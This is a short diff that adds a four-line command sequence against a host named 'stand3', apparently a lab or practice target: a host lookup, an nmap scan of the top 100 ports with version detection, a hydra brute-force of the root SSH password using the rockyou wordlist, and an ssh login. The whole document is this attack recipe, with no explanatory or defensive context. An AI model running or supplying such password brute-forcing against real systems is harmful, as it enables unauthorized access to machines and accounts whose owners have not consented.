@@ -1,0 +1,4 @@
+host stand3
+nmap --top-ports 100 -sV stand3
+hydra -l root -P /rockyou.txt stand3 ssh -s 22
+ssh stand3
